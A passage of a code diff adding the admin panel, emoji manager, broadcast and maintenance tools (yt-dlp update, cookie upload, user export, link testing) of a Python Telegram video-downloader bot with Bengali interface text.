+                   "মেনু + সব মেসেজ + ভিডিও ক্যাপশনে এখন প্রিমিয়াম ইমোজি।", reply_markup=kb(m.from_user.id))
+
+
+@dp.message(Command("resetemoji"))
+async def resetemoji(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    PREMIUM.clear()
+    db.execute("DELETE FROM premium"); db.commit()
+    await m.answer("♻️ Premium emoji cleared.", reply_markup=kb(m.from_user.id))
+
+
+@dp.message(Command("emojiid"))
+async def emojiid_help(m: Message):
+    if is_owner(m.from_user.id):
+        await m.answer("যেকোনো প্রিমিয়াম ইমোজি পাঠান — আমি তার ID বলে দেব।")
+
+
+EMJ_PAGE = 8
+
+
+def _unique_slots():
+    seen = {}
+    for e, d in SLOTS:
+        seen.setdefault(norm(e), d)
+    return list(seen.items())
+
+
+def v_emoji_manager(page=0):
+    items = _unique_slots()
+    pages = max(1, (len(items) + EMJ_PAGE - 1) // EMJ_PAGE)
+    page = max(0, min(page, pages - 1))
+    lines, rows = [], []
+    for i in range(page * EMJ_PAGE, min(len(items), (page + 1) * EMJ_PAGE)):
+        e, d = items[i]
+        lines.append(f"{'🟢' if e in PREMIUM else '⚪'} {e}  {d}")
+        rows.append([(f"{e} {d}", f"emj:pick:{i}")])
+    nav = []
+    if page > 0:
+        nav.append(("⬅ Prev", f"emj:page:{page - 1}"))
+    nav.append((f"{page + 1}/{pages}", "emj:noop"))
+    if page < pages - 1:
+        nav.append(("Next ➡", f"emj:page:{page + 1}"))
+    rows.append(nav)
+    rows.append([("🔙 Close", "x:close")])
+    return (hd("💎", "Emoji manager", "🟢 = premium set · ⚪ = default") + "\n".join(lines) +
+            "\n\nএকটা রো চাপুন, তারপর ওই স্লটের জন্য একটা প্রিমিয়াম ইমোজি পাঠান।"), ikb(*rows)
+
+
+@dp.message(Command("emojimanager"))
+async def emoji_manager_cmd(m: Message):
+    if is_owner(m.from_user.id):
+        txt, markup = v_emoji_manager(0)
+        await m.answer(txt, reply_markup=markup)
+
+
+@dp.callback_query(F.data.startswith("emj:"))
+async def emoji_manager_cb(c: CallbackQuery, state: FSMContext):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    parts = c.data.split(":")
+    act = parts[1]
+    if act == "noop":
+        return await c.answer()
+    if act == "page":
+        txt, markup = v_emoji_manager(int(parts[2]))
+        try:
+            await c.message.edit_text(txt, reply_markup=markup)
+        except Exception:
+            pass
+        return await c.answer()
+    if act == "pick":
+        items = _unique_slots()
+        i = int(parts[2])
+        if i >= len(items):
+            return await c.answer()
+        emoji = items[i][0]
+        await state.set_state(S.emoji_one)
+        await state.update_data(slot_emoji=emoji)
+        cur = PREMIUM.get(emoji)
+        await c.message.answer(f"💎 Setting premium emoji for: {emoji}\n\n"
+                               f"Current: {'set' if cur else 'default (not set)'}\n\n"
+                               "একটা প্রিমিয়াম ইমোজি পাঠান, অথবা /cancel।", reply_markup=back_kb())
+        return await c.answer()
+
+
+@dp.message(S.emoji_one)
+async def emoji_one_do(m: Message, state: FSMContext):
+    slot = (await state.get_data()).get("slot_emoji")
+    ents = [e for e in (m.entities or []) if e.type == "custom_emoji"]
+    if not ents:
+        return await m.answer("❌ ওটা প্রিমিয়াম ইমোজি ছিল না। একটা প্রিমিয়াম ইমোজি পাঠান, অথবা /cancel।")
+    cid = ents[0].custom_emoji_id
+    PREMIUM[norm(slot)] = cid
+    db.execute("INSERT OR REPLACE INTO premium(emoji,cid) VALUES(?,?)", (norm(slot), cid)); db.commit()
+    await state.clear()
+    await m.answer(f"✅ Saved for {slot}.", reply_markup=kb(m.from_user.id))
+    txt, markup = v_emoji_manager(0)
+    await m.answer(txt, reply_markup=markup)
+
+
+# ====================== admin panel ======================
+def v_panel():
+    pend = count("SELECT COUNT(*) FROM users WHERE status='pending'")
+    appr = count("SELECT COUNT(*) FROM users WHERE status='approved'")
+    dls = count("SELECT COUNT(*) FROM downloads WHERE ok=1")
+    fails = count("SELECT COUNT(*) FROM downloads WHERE ok=0")
+    tdy = count("SELECT COUNT(*) FROM downloads WHERE ok=1 AND created>=?", day_start())
+    modes = []
+    if flag("maintenance"):
+        modes.append("🛡 Maintenance ON")
+    if flag("open_access"):
+        modes.append("🔓 Open access ON")
+    txt = (hd("🔐", "Admin panel", f"yt-dlp {h(ytdlp_version())}") +
+           tree(f"👥 Approved users — <b>{appr}</b>", f"⏳ Pending — <b>{pend}</b>",
+                f"✅ Downloads done — <b>{dls}</b> (today <b>{tdy}</b>)", f"❌ Downloads failed — <b>{fails}</b>",
+                f"🔄 Active now — <b>{len(ACTIVE)}</b>", *modes))
+    return txt, ikb([(f"📥 Requests · {pend}", "adm:req", "primary"), ("📊 Stats", "adm:stats", "success")],
+                    [("👥 Users", "adm:users:0"), ("🔍 Find user", "adm:find")],
+                    [("📜 Recent", "adm:recent", "primary"), ("❌ Failures", "adm:fails", "danger")],
+                    [("🎛 Controls", "adm:ctl", "primary"), ("📅 Limits", "adm:lim")],
+                    [("🛠 Tools", "adm:tools", "success"), ("💎 Emoji", "set:emj")],
+                    [("📢 Broadcast", "adm:bc", "danger")])
+
+
+BACK_HOME = ("🔙 Back", "adm:home")
+
+
+def v_recent():
+    rows = db.execute("SELECT user_id, platform, ok, size_mb, created, kind FROM downloads ORDER BY id DESC LIMIT 15").fetchall()
+    lines = []
+    for uid, platform, ok, size_mb, created, kind in rows:
+        when = time.strftime("%m-%d %H:%M", time.localtime(created))
+        lines.append(f"{'✅' if ok else '❌'} {h((platform or '').title())}{' 🎧' if kind == 'audio' else ''} · {size_mb:.1f} MB · 🆔 {uid}\n   <i>{when}</i>")
+    return hd("📜", "Recent downloads") + ("\n".join(lines) if lines else "No downloads yet."), ikb([BACK_HOME])
+
+
+def v_fails():
+    rows = db.execute("SELECT user_id, platform, url, err, created FROM downloads WHERE ok=0 ORDER BY id DESC LIMIT 8").fetchall()
+    lines = [f"❌ {h((p or '').title())} · 🆔 {u} · <i>{fmt_ago(c)}</i>\n   <code>{h((e or '')[:110])}</code>" for u, p, _url, e, c in rows]
+    return hd("❌", "Recent failures") + ("\n\n".join(lines) if lines else "No failures 🎉"), ikb(
+        [("🧪 Test a link", "tool:test")], [BACK_HOME])
+
+
+def v_req():
+    rows = db.execute("SELECT user_id, name FROM users WHERE status='pending'").fetchall()
+    txt = hd("📥", "Requests") + ("\n".join(f"• {h(n or '—')} | 🆔 <code>{i}</code>" for i, n in rows) if rows else "No pending requests.")
+    btns = [[(f"✅ {(n or str(i))[:14]}", f"ap:{i}", "success"), (f"❌ {(n or str(i))[:14]}", f"rj:{i}", "danger")] for i, n in rows[:25]]
+    if rows:
+        btns.append([("✅ Approve all", "ua:aall:0", "success")])
+    return txt, ikb(*btns, [BACK_HOME])
+
+
+USERS_PAGE = 8
+ST_ICON = {"approved": "✅", "rejected": "❌", "banned": "⛔", "pending": "⏳"}
+
+
+def v_users(page=0):
+    total = count("SELECT COUNT(*) FROM users")
+    pages = max(1, (total + USERS_PAGE - 1) // USERS_PAGE)
+    page = max(0, min(page, pages - 1))
+    rows = db.execute("SELECT user_id, name, status FROM users ORDER BY COALESCE(last_seen, joined, 0) DESC LIMIT ? OFFSET ?",
+                      (USERS_PAGE, page * USERS_PAGE)).fetchall()
+    btns = [[(f"{ST_ICON.get(s, '•')} {(n or str(i))[:22]}", f"usr:{i}")] for i, n, s in rows]
+    nav = []
+    if page > 0:
+        nav.append(("⬅ Prev", f"adm:users:{page - 1}"))
+    nav.append((f"{page + 1}/{pages}", "emj:noop"))
+    if page < pages - 1:
+        nav.append(("Next ➡", f"adm:users:{page + 1}"))
+    return (hd("👥", "Users", f"{total} total") + "ইউজার চাপলে ডিটেইলস ও অ্যাকশন পাবেন।"), ikb(*btns, nav, [BACK_HOME])
+
+
+def v_user(uid):
+    r = db.execute("SELECT user_id, name, username, status, joined, last_seen FROM users WHERE user_id=?", (uid,)).fetchone()
+    if not r:
+        return hd("🔍", "User") + "পাওয়া যায়নি।", ikb([BACK_HOME])
+    i, n, un, st, joined, seen = r
+    ok = count("SELECT COUNT(*) FROM downloads WHERE user_id=? AND ok=1", i)
+    bad = count("SELECT COUNT(*) FROM downloads WHERE user_id=? AND ok=0", i)
+    mb = count("SELECT SUM(size_mb) FROM downloads WHERE user_id=? AND ok=1", i)
+    txt = hd("👤", "User card") + tree(
+        f"👤 {h(n or '—')}", f"🔗 {('@' + h(un)) if un else '—'}", f"🆔 <code>{i}</code>",
+        f"{ST_ICON.get(st, '•')} Status — <b>{h(st)}</b>",
+        f"📅 Joined — <b>{time.strftime('%Y-%m-%d', time.localtime(joined)) if joined else '—'}</b>",
+        f"🕒 Last seen — <b>{fmt_ago(seen)}</b>",
+        f"✅ {ok} downloads · ❌ {bad} failed · 📦 {mb:.0f} MB · 📅 today {today_count(i)}")
+    row = []
+    if st != "approved":
+        row.append(("✅ Approve", f"ua:ap:{i}", "success"))
+    if st != "banned":
+        row.append(("🚫 Ban", f"ua:ban:{i}", "danger"))
+    else:
+        row.append(("🔓 Unban", f"ua:unban:{i}", "success"))
+    return txt, ikb(row, [("🔙 Users", "adm:users:0")])
+
+
+def v_stats():
+    rows = db.execute("SELECT platform, COUNT(*), SUM(size_mb) FROM downloads WHERE ok=1 GROUP BY platform").fetchall()
+    lines = [f"{PLAT.get(p, ('•', p))[0]} {h(p.title())} — <b>{n}</b> files · <b>{(mb or 0):.0f} MB</b>" for p, n, mb in rows] or ["No downloads yet."]
+    ok = count("SELECT COUNT(*) FROM downloads WHERE ok=1")
+    bad = count("SELECT COUNT(*) FROM downloads WHERE ok=0")
+    rate = f"{ok * 100 / (ok + bad):.0f}%" if ok + bad else "—"
+    wk = count("SELECT COUNT(*) FROM downloads WHERE ok=1 AND created>=?", int(time.time()) - 7 * 86400)
+    mp3 = count("SELECT COUNT(*) FROM downloads WHERE ok=1 AND kind='audio'")
+    top = db.execute("SELECT d.user_id, COALESCE(u.name,''), COUNT(*) c FROM downloads d LEFT JOIN users u ON u.user_id=d.user_id "
+                     "WHERE d.ok=1 GROUP BY d.user_id ORDER BY c DESC LIMIT 5").fetchall()
+    toplines = [f"{k}. {h(n[:18] or i)} — <b>{c}</b>" for k, (i, n, c) in enumerate(top, 1)] or ["—"]
+    txt = (hd("📊", "Stats") + tree(*lines) + "\n\n" +
+           tree(f"✅ Success rate — <b>{rate}</b>", f"📅 Today — <b>{count('SELECT COUNT(*) FROM downloads WHERE ok=1 AND created>=?', day_start())}</b>",
+                f"📈 Last 7 days — <b>{wk}</b>", f"🎧 MP3 — <b>{mp3}</b>") + "\n\n🏆 <b>Top users</b>\n" + tree(*toplines))
+    return txt, ikb([BACK_HOME])
+
+
+CTL_KEYS = [("open_access", "🔓 Open access (approval লাগবে না)"), ("maintenance", "🛡 Maintenance mode"),
+            ("notify_dl", "🔔 Notify me on downloads"), ("fwd_owner", "📎 Forward videos to me"),
+            ("p_youtube", "▶️ YouTube"), ("p_tiktok", "🎵 TikTok"), ("p_instagram", "📸 Instagram"),
+            ("p_facebook", "📘 Facebook"), ("p_other", "🌐 More sites")]
+
+
+def v_controls():
+    rows = []
+    for k, lbl in CTL_KEYS:
+        on = flag(k)
+        rows.append([(f"{'🟢' if on else '🔴'} {lbl}", f"tg:{k}", "success" if on else "danger")])
+    rows.append([BACK_HOME])
+    return hd("🎛", "Controls", "tap to toggle") + "🟢 = ON · 🔴 = OFF", ikb(*rows)
+
+
+def v_limits():
+    cur = int(setting("daily_limit", "0") or 0)
+    rows = [[(f"{'✅ ' if cur == n else ''}{'Unlimited' if n == 0 else n}", f"lim:{n}", "success" if cur == n else "primary") for n in (0, 5, 10)],
+            [(f"{'✅ ' if cur == n else ''}{n}", f"lim:{n}", "success" if cur == n else "primary") for n in (20, 50, 100)],
+            [BACK_HOME]]
+    return hd("📅", "Daily limit", "per user · owners exempt") + tree(f"📅 Current — <b>{'Unlimited' if not cur else str(cur) + ' / day'}</b>"), ikb(*rows)
+
+
+def v_tools():
+    ck = active_cookies()
+    txt = (hd("🛠", "Tools", "engine status") + tree(
+        f"🔄 yt-dlp — <b>{h(ytdlp_version())}</b>",
+        f"🎞 ffmpeg — <b>{'✅ yes' if FFMPEG else '❌ missing (HD merge/MP3 off)'}</b>",
+        f"⚙️ JS runtime — <b>{h(JS_RUNTIME) if JS_RUNTIME else '❌ none (YouTube may fail)'}</b>",
+        f"🍪 Cookies — <b>{'✅ loaded' if ck else '— none'}</b>",
+        f"📡 Proxy — <b>{'✅ set' if PROXY_URL else '— none'}</b>",
+        f"🔁 Cobalt fallback — <b>{'✅ set' if COBALT_API else '— none'}</b>",
+        f"📸 Instagram API — <b>{'✅ set' if IG_API else '— none'}</b>",
+        f"📦 Max upload — <b>{MAX_UPLOAD_MB:.0f} MB</b>{' (local API)' if LOCAL_API else ''}"))
+    return txt, ikb([("🔄 Update yt-dlp", "tool:update", "primary"), ("🧪 Test link", "tool:test", "success")],
+                    [("🍪 Upload cookies", "tool:cookies", "primary"), ("🗑 Delete cookies", "tool:delcookies", "danger")],
+                    [("🧹 Clear temp", "tool:clean"), ("💾 Export users", "tool:export")],
+                    [BACK_HOME])
+
+
+@dp.message(Command("panel"))
+@dp.message(ANY(B_ADMIN))
+async def admin_panel(m: Message):
+    if not is_owner(m.from_user.id):
+        return await m.answer("⛔ Admin only.")
+    txt, k = v_panel()
+    await m.answer(txt, reply_markup=k)
+
+
+async def show(c: CallbackQuery, view):
+    text, markup = view
+    try:
+        await c.message.edit_text(text, reply_markup=markup)
+    except Exception:
+        try:
+            await c.message.answer(text, reply_markup=markup)
+        except Exception:
+            pass
+
+
+@dp.callback_query(F.data.startswith("adm:"))
+async def admin_cb(c: CallbackQuery, state: FSMContext):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    parts = c.data.split(":")
+    act = parts[1]
+    views = {"home": v_panel, "req": v_req, "stats": v_stats, "recent": v_recent, "fails": v_fails,
+             "ctl": v_controls, "lim": v_limits, "tools": v_tools}
+    if act in views:
+        await show(c, views[act]())
+    elif act == "users":
+        await show(c, v_users(int(parts[2]) if len(parts) > 2 else 0))
+    elif act == "find":
+        await state.set_state(S.find_user)
+        await c.message.answer(hd("🔍", "Find user") + "ইউজারের ID বা @username পাঠান।\n\n/cancel to abort.", reply_markup=back_kb())
+    elif act == "bc":
+        await state.set_state(S.broadcast)
+        await c.message.answer(hd("📢", "Broadcast") + "সব approved ইউজারকে যে মেসেজ পাঠাতে চান সেটা পাঠান (টেক্সট/ছবি/ভিডিও যেকোনো কিছু)।\n\n/cancel to abort.",
+                               reply_markup=back_kb())
+    await c.answer()
+
+
+@dp.callback_query(F.data.startswith("tg:"))
+async def toggle_cb(c: CallbackQuery):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    k = c.data.split(":", 1)[1]
+    if k in dict(CTL_KEYS):
+        set_setting(k, "0" if flag(k) else "1")
+        if k == "maintenance" and flag(k):
+            await c.message.answer("🛡 Maintenance ON — শুধু owner বট ব্যবহার করতে পারবে। মেসেজ বদলাতে: <code>/maintmsg আপনার টেক্সট</code>")
+    await show(c, v_controls())
+    await c.answer("Updated")
+
+
+@dp.message(Command("maintmsg"))
+async def maintmsg(m: Message):
+    if is_owner(m.from_user.id):
+        t = (m.text or "").split(maxsplit=1)
+        set_setting("maint_msg", t[1] if len(t) > 1 else "")
+        await m.answer("✅ Maintenance message saved.")
+
+
+@dp.callback_query(F.data.startswith("lim:"))
+async def limit_cb(c: CallbackQuery):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    set_setting("daily_limit", int(c.data.split(":")[1]))
+    await show(c, v_limits())
+    await c.answer("Saved")
+
+
+@dp.callback_query(F.data.startswith("usr:"))
+async def user_card_cb(c: CallbackQuery):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    await show(c, v_user(int(c.data.split(":")[1])))
+    await c.answer()
+
+
+async def _set_status(bot, uid, status, tell=None):
+    db.execute("INSERT INTO users(user_id,name,username,status,joined) VALUES(?,?,?,?,?) "
+               "ON CONFLICT(user_id) DO UPDATE SET status=excluded.status", (uid, str(uid), "", status, int(time.time())))
+    db.commit()
+    if tell:
+        try:
+            await bot.send_message(uid, tell)
+        except Exception:
+            pass
+
+
+@dp.callback_query(F.data.startswith("ua:"))
+async def user_action_cb(c: CallbackQuery):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    _, act, uid = c.data.split(":")
+    uid = int(uid)
+    if act == "aall":
+        rows = db.execute("SELECT user_id FROM users WHERE status='pending'").fetchall()
+        for (i,) in rows:
+            await _set_status(c.bot, i, "approved", "✅ আপনার অ্যাক্সেস অনুমোদিত হয়েছে! /start দিয়ে শুরু করুন।")
+        await show(c, v_req())
+        return await c.answer(f"Approved {len(rows)}")
+    if is_owner(uid) and act == "ban":
+        return await c.answer("❌ Owner-কে ban করা যায় না।", show_alert=True)
+    if act == "ap":
+        await _set_status(c.bot, uid, "approved", "✅ আপনার অ্যাক্সেস অনুমোদিত হয়েছে! /start দিয়ে শুরু করুন।")
+    elif act == "ban":
+        await _set_status(c.bot, uid, "banned", "⛔ You have been permanently banned from this bot.")
+    elif act == "unban":
+        await _set_status(c.bot, uid, "approved", "✅ আপনার ban তুলে নেওয়া হয়েছে। /start দিন।")
+    await show(c, v_user(uid))
+    await c.answer("Done")
+
+
+@dp.callback_query(F.data.startswith("ap:") | F.data.startswith("rj:"))
+async def ap_rj_cb(c: CallbackQuery):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    act, uid = c.data.split(":")
+    uid = int(uid)
+    status = "approved" if act == "ap" else "rejected"
+    db.execute("UPDATE users SET status=? WHERE user_id=?", (status, uid)); db.commit()
+    msg = ("✅ <b>আপনার অ্যাক্সেস অনুমোদিত হয়েছে!</b> 🎉\n/start দিয়ে শুরু করুন।" if act == "ap"
+           else "❌ আপনার অ্যাক্সেস রিকোয়েস্ট বাতিল করা হয়েছে।")
+    try:
+        await c.bot.send_message(uid, msg)
+    except Exception:
+        pass
+    try:
+        await c.message.edit_text((c.message.text or "") + f"\n\n{'✅ Accepted' if act == 'ap' else '❌ Rejected'}")
+    except Exception:
+        pass
+    await c.answer("Done")
+
+
+def _parse_uid(text):
+    t = (text or "").strip().lstrip("@")
+    if t.lstrip("-").isdigit():
+        return int(t)
+    r = db.execute("SELECT user_id FROM users WHERE LOWER(username)=?", (t.lower(),)).fetchone()
+    return r[0] if r else None
+
+
+@dp.message(S.find_user)
+async def find_user_do(m: Message, state: FSMContext):
+    await state.clear()
+    uid = _parse_uid(m.text)
+    if uid is None:
+        return await m.answer("❌ ইউজার পাওয়া যায়নি।", reply_markup=kb(m.from_user.id))
+    txt, markup = v_user(uid)
+    await m.answer(txt, reply_markup=markup)
+
+
+@dp.message(Command("user"))
+async def user_cmd(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    a = (m.text or "").split(maxsplit=1)
+    uid = _parse_uid(a[1]) if len(a) > 1 else None
+    if uid is None:
+        return await m.answer("Usage: /user USER_ID বা @username")
+    txt, markup = v_user(uid)
+    await m.answer(txt, reply_markup=markup)
+
+
+@dp.message(Command("ban"))
+async def ban_cmd(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    a = (m.text or "").split()[1:]
+    if not a or not a[0].lstrip("-").isdigit():
+        return await m.answer("Usage: /ban USER_ID")
+    uid = int(a[0])
+    if is_owner(uid):
+        return await m.answer("❌ Can't ban an owner.")
+    await _set_status(m.bot, uid, "banned", "⛔ You have been permanently banned from this bot.")
+    await m.answer(f"🚫 User {uid} banned.")
+
+
+@dp.message(Command("unban"))
+async def unban_cmd(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    a = (m.text or "").split()[1:]
+    if not a or not a[0].lstrip("-").isdigit():
+        return await m.answer("Usage: /unban USER_ID")
+    await _set_status(m.bot, int(a[0]), "approved", "✅ আপনার ban তুলে নেওয়া হয়েছে। /start দিন।")
+    await m.answer(f"✅ User {a[0]} unbanned.")
+
+
+@dp.message(S.broadcast)
+async def broadcast_do(m: Message, state: FSMContext):
+    await state.clear()
+    users = db.execute("SELECT user_id FROM users WHERE status='approved'").fetchall()
+    note = await m.answer(f"📢 Sending to {len(users)} users…")
+    ok = fail = 0
+    for (uid,) in users:
+        try:
+            await m.bot.copy_message(uid, m.chat.id, m.message_id)
+            ok += 1
+        except TelegramRetryAfter as e:
+            await asyncio.sleep(e.retry_after + 1)
+            try:
+                await m.bot.copy_message(uid, m.chat.id, m.message_id)
+                ok += 1
+            except Exception:
+                fail += 1
+        except Exception:
+            fail += 1
+        await asyncio.sleep(0.05)
+    try:
+        await note.delete()
+    except Exception:
+        pass
+    await m.answer(hd("📢", "Broadcast done") + tree(f"✅ Delivered — <b>{ok}</b>", f"❌ Failed — <b>{fail}</b>"), reply_markup=kb(m.from_user.id))
+
+
+# ====================== tools: update / cookies / test / export ======================
+async def pip_update():
+    p = await asyncio.create_subprocess_exec(sys.executable, "-m", "pip", "install", "-U", "--pre", "--quiet",
+                                             "--disable-pip-version-check", "yt-dlp[default]",
+                                             stdout=asyncio.subprocess.PIPE, stderr=asyncio.subprocess.STDOUT)
+    out, _ = await asyncio.wait_for(p.communicate(), 300)
+    return p.returncode, out.decode(errors="ignore")[-400:]
+
+
+def restart_process():
+    os.execv(sys.executable, [sys.executable] + sys.argv)
+
+
+async def run_update(bot, chat_id):
+    old = ytdlp_version()
+    msg = await bot.send_message(chat_id, "🔄 yt-dlp আপডেট হচ্ছে… <i>(১-২ মিনিট লাগতে পারে)</i>")
+    try:
+        rc, out = await pip_update()
+    except Exception as e:
+        return await msg.edit_text(f"❌ Update failed: <code>{h(e)}</code>")
+    importlib.invalidate_caches()
+    new = ytdlp_version()
+    if rc != 0:
+        return await msg.edit_text(f"❌ Update failed (code {rc})\n<code>{h(out)}</code>")
+    if new != old:
+        await msg.edit_text(hd("🎉", "Updated", f"{h(old)} → {h(new)}") + "নতুন ভার্সন চালু করতে বট রিস্টার্ট হচ্ছে…")
+        await asyncio.sleep(1.5)
+        restart_process()
+    await msg.edit_text(hd("✅", "Already latest", h(new)) + "yt-dlp ইতিমধ্যে সর্বশেষ ভার্সনে আছে।")
+
+
+@dp.message(Command("update"))
+async def update_cmd(m: Message):
+    if is_owner(m.from_user.id):
+        await run_update(m.bot, m.chat.id)
+
+
+@dp.callback_query(F.data.startswith("tool:"))
+async def tool_cb(c: CallbackQuery, state: FSMContext):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    act = c.data.split(":", 1)[1]
+    if act == "update":
+        await c.answer("Updating…")
+        return await run_update(c.bot, c.message.chat.id)
+    if act == "cookies":
+        await state.set_state(S.cookies)
+        await c.message.answer(hd("🍪", "Upload cookies", "Netscape format") +
+                               "লগইন করা ব্রাউজার থেকে এক্সপোর্ট করা <b>cookies.txt</b> ফাইলটা এখানে পাঠান।\n\n"
+                               "• Instagram + YouTube দুটোর কুকি একই ফাইলে থাকলে সবচেয়ে ভালো।\n"
+                               "• Chrome/Firefox এক্সটেনশন \"Get cookies.txt LOCALLY\" ব্যবহার করুন।\n"
+                               "• ⚠️ এটা আপনার একাউন্টের লগইন — কাউকে দেবেন না; পাঠানোর পর চ্যাট থেকে মেসেজটা ডিলিট করে দিন।\n"
+                               "• ভালো হয় একটা আলাদা (dummy) একাউন্টের কুকি ব্যবহার করলে।\n\n/cancel to abort.",
+                               reply_markup=back_kb())
+    elif act == "delcookies":
+        try:
+            os.remove(COOKIES_UPLOADED)
+            await c.message.answer("🗑 Uploaded cookies deleted.")
+        except OSError:
+            await c.message.answer("কোনো uploaded cookies নেই।")
+    elif act == "clean":
+        if ACTIVE:
+            return await c.answer("এখন ডাউনলোড চলছে — শেষ হলে আবার চাপুন।", show_alert=True)
+        n = 0
+        for f in os.listdir(DL_DIR):
+            shutil.rmtree(os.path.join(DL_DIR, f), ignore_errors=True)
+            n += 1
+        await c.message.answer(f"🧹 Cleared {n} temp folders.")
+    elif act == "export":
+        rows = db.execute("SELECT user_id,name,username,status,joined,last_seen FROM users").fetchall()
+        buf = io.StringIO()
+        w = csv.writer(buf)
+        w.writerow(["user_id", "name", "username", "status", "joined", "last_seen"])
+        w.writerows(rows)
+        await c.message.answer_document(BufferedInputFile(buf.getvalue().encode("utf-8-sig"), filename="users.csv"),
+                                        caption="💾 Users export")
+    elif act == "test":
+        await state.set_state(S.test_link)
+        await c.message.answer(hd("🧪", "Test link") + "একটা লিংক পাঠান — ডাউনলোড না করে সব পদ্ধতি টেস্ট করে রিপোর্ট দেব।\n\n/cancel to abort.",
+                               reply_markup=back_kb())
+    await c.answer()
+
+
+@dp.message(S.cookies, F.document)
+async def cookies_do(m: Message, state: FSMContext):
+    doc = m.document
+    if (doc.file_size or 0) > 3 * 1024 * 1024:
+        return await m.answer("❌ ফাইল অনেক বড় (৩ MB এর বেশি)।")
+    buf = io.BytesIO()
+    await m.bot.download(doc, destination=buf)
+    txt = buf.getvalue().decode("utf-8", "ignore")
+    if "\t" not in txt:
+        return await m.answer("❌ এটা Netscape cookies.txt ফরম্যাট মনে হচ্ছে না। আবার চেষ্টা করুন বা /cancel।")
+    with open(COOKIES_UPLOADED, "w", encoding="utf-8") as f:
+        f.write(txt)
+    doms = {ln.split("\t")[0].lstrip(".") for ln in txt.splitlines() if ln and not ln.startswith("#") and "\t" in ln}
+    has = lambda d: any(d in x for x in doms)
+    await state.clear()
+    await m.answer(hd("🍪", "Cookies saved") + tree(
+        f"▶️ YouTube — <b>{'✅' if has('youtube') or has('google') else '—'}</b>",
+        f"📸 Instagram — <b>{'✅' if has('instagram') else '—'}</b>",
+        f"📘 Facebook — <b>{'✅' if has('facebook') else '—'}</b>",
+        f"🎵 TikTok — <b>{'✅' if has('tiktok') else '—'}</b>") +
+        "\nএখন থেকেই কাজ করবে (রিস্টার্ট লাগবে না)। নিরাপত্তার জন্য ফাইলের মেসেজটা ডিলিট করুন।", reply_markup=kb(m.from_user.id))
+
+
+@dp.message(S.cookies)
+async def cookies_wrong(m: Message):
+    await m.answer("📎 cookies.txt ফাইলটা (document হিসেবে) পাঠান, অথবা /cancel।")
+
+
+@dp.message(Command("cookies"))
+async def cookies_cmd(m: Message, state: FSMContext):
+    if is_owner(m.from_user.id):
+        await state.set_state(S.cookies)
+        await m.answer("🍪 cookies.txt ফাইলটা পাঠান (বা /cancel)।", reply_markup=back_kb())
+
+
+@dp.message(Command("delcookies"))
+async def delcookies_cmd(m: Message):
+    if is_owner(m.from_user.id):
+        try:
+            os.remove(COOKIES_UPLOADED)
+            await m.answer("🗑 Uploaded cookies deleted.")
+        except OSError:
+            await m.answer("কোনো uploaded cookies নেই।")
+
+
+async def run_test(m: Message, url):
+    platform = detect_platform(url)
+    if not platform:
+        return await m.answer("🔗 সাপোর্টেড নয় এমন সাইট।")
+    url = clean_url(url, platform)
+    note = await m.answer("🧪 Testing all methods…")
+    lines = await asyncio.to_thread(blocking_probe, url, platform)
+    await note.edit_text(hd("🧪", "Test report", PLAT[platform][1]) + "\n".join(lines) +
+                         f"\n\n🔄 yt-dlp {h(ytdlp_version())} · ⚙️ JS {h(JS_RUNTIME or 'none')} · 🍪 {'yes' if active_cookies() else 'no'}",
+                         disable_web_page_preview=True)
+
+
+@dp.message(S.test_link)
+async def test_state(m: Message, state: FSMContext):
+    await state.clear()
+    links = extract_links(m.text, 1)
+    if not links:
+        return await m.answer("❌ লিংক পাওয়া যায়নি।", reply_markup=kb(m.from_user.id))
+    await run_test(m, links[0])
+
+
+@dp.message(Command("test"))
+async def test_cmd(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    links = extract_links(m.text, 1)
+    if not links:
+        return await m.answer("Usage: <code>/test https://…</code>")
+    await run_test(m, links[0])
+
+
+@dp.message(Command("diag"))
+async def diag_cmd(m: Message):
+    if is_owner(m.from_user.id):
+        txt, markup = v_tools()
+        await m.answer(txt, reply_markup=markup)
+
+
+# ====================== auto link detection (বাটন ছাড়াই) + fallbacks ======================
+@dp.message(StateFilter(None), F.text.regexp(r"https?://\S+"))
+async def auto_link(m: Message):
+    """যেকোনো সাপোর্টেড লিংক সরাসরি চ্যাটে পেস্ট করলেই ডাউনলোড শুরু।"""
+    await handle_links(m, extract_links(m.text))
+
+
+def has_custom_emoji(m: Message):
+    return is_owner(m.from_user.id) and any(e.type == "custom_emoji" for e in (m.entities or []))
+
+
+@dp.message(StateFilter(None), has_custom_emoji)
+async def emoji_ids(m: Message):
+    lines = [f"{h(e.extract_from(m.text))} → <code>{e.custom_emoji_id}</code>" for e in m.entities if e.type == "custom_emoji"]
+    await m.answer("\n".join(lines) + "\n\n/setemoji বা /setpack দিয়ে অটো সেভ হয় — কোড এডিট লাগে না।")
+
+
+@dp.message(StateFilter(None), F.text, ~F.text.startswith("/"))
+async def fallback_text(m: Message):
+    await m.answer("🔗 একটা ভিডিও লিংক পাঠান — আমি ডাউনলোড করে দেব।\n<i>Paste a video link to begin.</i>", reply_markup=kb(m.from_user.id))
+
+
+@dp.errors()
+async def global_error_handler(event: ErrorEvent):
+    exc = event.exception
+    log.exception("unhandled update error", exc_info=(type(exc), exc, exc.__traceback__))
+    upd = event.update
+    try:
+        if upd.message:
+            await upd.message.answer("⚠️ দুঃখিত, সাময়িক সমস্যা হয়েছে। আবার চেষ্টা করুন।")
+        elif upd.callback_query:
+            await upd.callback_query.answer("⚠️ Error — try again", show_alert=True)
+    except Exception:
+        pass
+    return True
+
+
+# ====================== background jobs + main ======================
+async def temp_cleaner():
+    while True:
+        await asyncio.sleep(1800)
+        now = time.time()
